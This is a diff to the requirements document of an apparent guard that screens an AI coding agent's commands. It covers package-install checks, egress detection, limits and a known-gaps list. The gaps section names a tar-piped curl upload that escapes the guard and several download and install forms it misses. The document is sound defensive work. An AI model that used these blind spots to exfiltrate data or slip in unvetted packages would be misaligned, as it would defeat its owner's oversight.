@@ -78,11 +78,11 @@ already known are in [Known gaps](#known-gaps).
 - **FR-15, unowned install:** A download that the same command runs is denied or
   asked about. A package install whose name did not come from the owner or the
   project is looked up on npm or PyPI, and asked about if it comes from another
-  package manager, a URL or a repository. A manifest does not vouch for a package it
-  gained since the agent first wrote it in the session
-  ([ADR-0034](adr/0034-a-manifest-does-not-vouch-for-what-the-agent-wrote.md)). For
-  installs, `d5_mode` decides whether the result is enforced
-  ([ADR-0011](adr/0011-d5-gates-and-shadow-rollout.md)).
+  package manager, a URL or a repository. In a git repository, a manifest vouches only for
+  what the last commit has: a package it gained since is checked like one that the command
+  names, until it is installed or committed
+  ([ADR-0034](adr/0034-a-manifest-vouches-for-what-is-committed.md)). For installs, `d5_mode` decides whether the
+  result is enforced ([ADR-0011](adr/0011-d5-gates-and-shadow-rollout.md)).
 - **FR-16, off-project reach:** A read of a cloud metadata service asks. So
   does a `curl` or `wget` upload to object storage, a paste site, a bare public
   IP or a public host the project has not used, unless the host is on the egress
@@ -169,7 +169,6 @@ with `--state-dir <path>`:
 |---|---|
 | `config.json` | The owner's settings. Every key is optional. |
 | `registry-cache.json` | D5's registry answers |
-| `manifests/<session>.jsonl` | The names each manifest had before the agent first wrote it in the session, for D5 |
 | `<project>/tools.lock.json` | D1's baselines |
 | `<project>/egress-allow.json` | Hosts added with `allow-host` |
 | `<project>/session-allow.json` | Paths and tools the owner exempted |
@@ -189,7 +188,7 @@ first and the model call comes last.
 | Arg bound | Question a call too large to scan or parse | ask | [0018](adr/0018-an-argument-too-large-to-scan-asks.md), [0020](adr/0020-a-shell-command-too-large-to-parse-asks.md) |
 | Prefilter | Let every file read through | allow | [0024](adr/0024-a-file-read-is-always-allowed.md) |
 | D2, self-write | Protect the control surface, and the guard from tampering | deny, ask | [0005](adr/0005-d2-reads-shell-commands-over-inclusively.md), [0008](adr/0008-d2-denies-a-target-repeated-past-a-cap.md), [0013](adr/0013-a-git-hook-write-asks.md), [0014](adr/0014-outside-the-cwd-a-verdict-softens-to-an-ask.md), [0017](adr/0017-a-skill-directory-is-a-control-surface.md), [0021](adr/0021-the-judge-rules-on-what-the-detectors-leave-open.md), [0027](adr/0027-d2-tiers-agent-files-by-what-they-can-do.md), [0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md), [0031](adr/0031-the-guard-reads-a-repositorys-remotes-from-its-config-file.md) |
-| D5, unowned install | Stop code whose name the agent learned from something it read. Installs are only recorded by default. | deny, ask | [0011](adr/0011-d5-gates-and-shadow-rollout.md), [0034](adr/0034-a-manifest-does-not-vouch-for-what-the-agent-wrote.md) |
+| D5, unowned install | Stop code whose name the agent learned from something it read. Installs are only recorded by default. | deny, ask | [0011](adr/0011-d5-gates-and-shadow-rollout.md), [0034](adr/0034-a-manifest-vouches-for-what-is-committed.md) |
 | D3, secret egress | Stop a known secret leaving for an unknown host | deny, ask | [0012](adr/0012-a-harness-session-id-is-not-a-candidate-secret.md), [0019](adr/0019-an-uncertain-channel-asks.md), [0025](adr/0025-d3-looks-for-the-owners-own-secrets.md) |
 | D4, bulk egress | Question a large send to an unknown host | ask | [0004](adr/0004-an-ask-stays-an-ask.md) |
 | D6a, off-project reach | Question a cloud metadata read or an upload | ask | [0015](adr/0015-d6a-metadata-asks-until-counted.md) |
@@ -227,21 +226,10 @@ Each limit is a key in `config.json`, unless the table says otherwise.
 | `intent_char_cap`: length of each of those messages | 2,000 characters | The message is cut |
 | `judge.timeout_ms`: wait for the judge, never over 10 s | 5 s | The judge asks |
 | `d5_registry_timeout_ms`: wait for a registry | 1.5 s | D5 asks |
-| All of D5's registry lookups for one call (fixed) | 2 s | D5 asks |
+| All of D5's registry lookups for one call, and its wait for `git` (fixed) | 2 s | D5 asks. Without `git`'s answer, the manifests vouch for all they have |
 | The repository's config file, read for the project's remotes (fixed) | 1 MB | The project's remotes are not known hosts |
 | Registry response size (fixed) | 5 MB | D5 asks |
 | Packages of one command that D5 checks (fixed) | 100 | D5 asks |
-| Time in which D5 reads the manifests for one call (fixed) | 3 s | D5 asks about an install if the agent wrote a manifest in the session, and a manifest it had no time to save counts as empty before |
-| Names that D5 takes for a manifest that one call writes (fixed) | 200, and 8 places for each | D5 misses what the others gained |
-| Changes of directory, heredocs and separate commands in one call that D5 follows, those in the scripts it writes included (fixed) | 1,000 of each, 3 levels of quotes, and 64 KB for one command | D5 checks a later install in the wrong directory, and can miss that the same call changes the manifest first |
-| Runs of the scripts that one call writes (fixed) | 8 runs of each, and 2 MB of text in all | D5 can miss what a later run writes |
-| Commands in one pipe among which D5 looks for what runs a heredoc (fixed) | 8 | D5 misses what the heredoc writes |
-| Commands in one call among which D5 looks for an install (fixed) | The last 1,000 | D5 can check an earlier one in the wrong directory |
-| Directories in which D5 looks for an install that it cannot place in the command's text (fixed) | 8 | D5 misses what the manifests of the others gained |
-| Requirements files that one install names, the files that each includes, and local Python projects that it names (fixed) | 200 of each | D5 misses what the others gained |
-| Workspace folders that D5 looks for (fixed) | 2 levels for `**`, which skips hidden folders and those of builds and dependencies, such as `vendor`; 200 folders for each part of a pattern but the last; a root up to 6 levels up; 50,000 lookups in one call | D5 misses what the members past it gained |
-| Manifest, lockfile, and all of them together, read for one call (fixed) | 2 MB, 16 MB and 48 MB | Their packages are not known, or not checked |
-| What D5 saves about the manifests of one session (fixed) | 8 MB | D5 misses what the later ones gained |
 | `d5_registry_cache_ttl_days`: how long D5 trusts "this package exists" | 7 days | D5 looks it up again |
 | `d5_negative_cache_ttl_days`: how long D5 trusts "no such package" | 1 day | D5 looks it up again |
 | `d5_fresh_days`: age under which a package is new | 90 days | The package is not new |
@@ -305,6 +293,8 @@ Where the guard falls short of a requirement.
   `tar czf - . | curl --data-binary @- <url>`, so the guard does not ask.
 - **FR-14:** some slow commands outlast the hook's time limit, and the harness
   then decides without the guard.
+- **FR-15:** a package in a manifest is not noticed when it is committed, or in the other
+  cases that [ADR-0034](adr/0034-a-manifest-vouches-for-what-is-committed.md) lists.
 - **FR-15:** the guard notices that a download is run only in the forms
   [ADR-0011](adr/0011-d5-gates-and-shadow-rollout.md) lists. It misses one that is
   renamed, unpacked or kept in a variable first, as in
@@ -321,26 +311,6 @@ Where the guard falls short of a requirement.
   download, one that shares its name with a download in another function or another
   branch of a `case`, or one whose name changes in a function call or through
   `xargs -I %`.
-- **FR-15:** a package that the agent wrote into a manifest is missed when the write
-  does not name the manifest or names it through a shell variable, when the install runs
-  in a directory or is given a path that a variable or a substitution names, when the
-  agent also writes it into a lockfile, and when a later session installs it. It is also
-  missed:
-  - in a requirements file under another name, as in `pip install -r deps.txt`, and in
-    `setup.py` and `setup.cfg`
-  - in npm `overrides` and yarn `resolutions`, and in the manifest of a local package
-    that a `package.json` names with `file:`
-  - in a group that `pip install --group` names, and in an extra that another extra or a
-    flag such as `uv pip install --all-extras` names
-  - in a workspace member that a pattern with braces, brackets or `?`, or a one-line
-    list in `pnpm-workspace.yaml`, names
-  - at an install D5 does not know, such as `uv sync`, `poetry install`, `cargo build`,
-    and `pipx install` or `uvx` with a local project
-  - past the [limits](#limits) on what the guard reads and saves
-
-  In `node bump.js package.json && npm install`, D5 does not know that the program
-  writes the manifest, and checks only the next install
-  ([ADR-0034](adr/0034-a-manifest-does-not-vouch-for-what-the-agent-wrote.md)).
 - **FR-16:** recon and tunnel tools are not covered.
 - **FR-19:** the logs hide a secret written as FR-7 matches it. One that the
   command spells in pieces, as in `"first-half""second-half"`, is logged as it is.
